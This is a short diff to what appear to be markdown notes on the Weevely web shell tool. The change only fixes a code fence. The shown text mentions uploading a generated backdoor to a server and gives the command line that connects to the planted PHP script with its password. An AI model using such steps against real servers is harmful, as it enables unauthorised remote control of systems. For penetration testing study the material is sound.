@@ -10,7 +10,7 @@ this will generate the backdoor and then it needs to be uploaded to the server. 
 
 To run weevely run the following cmd 
 
-''' weevely https://target.site/path/to/script.php passwordforweevelyscript ```
+``` weevely https://target.site/path/to/script.php passwordforweevelyscript ```
 
 ## Comments
 
